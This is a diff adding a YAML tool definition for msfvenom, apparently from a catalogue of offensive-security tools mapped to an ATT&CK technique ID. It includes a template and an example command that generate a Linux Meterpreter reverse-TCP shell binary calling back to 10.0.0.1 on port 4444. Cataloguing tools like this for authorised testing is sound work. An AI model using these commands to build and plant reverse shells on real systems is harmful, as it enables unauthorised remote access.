@@ -1,0 +1,11 @@
+name: msfvenom
+purpose: Metasploit payload generator and encoder
+binary: msfvenom
+invocations:
+  - description: Generate reverse shell
+    template: "msfvenom -p {payload} LHOST={lhost} LPORT={lport} -f {format} -o {outfile}"
+    example: "msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=10.0.0.1 LPORT=4444 -f elf -o shell"
+  - description: List payloads
+    template: "msfvenom -l payloads"
+attack_technique_ids:
+  - T1587.001
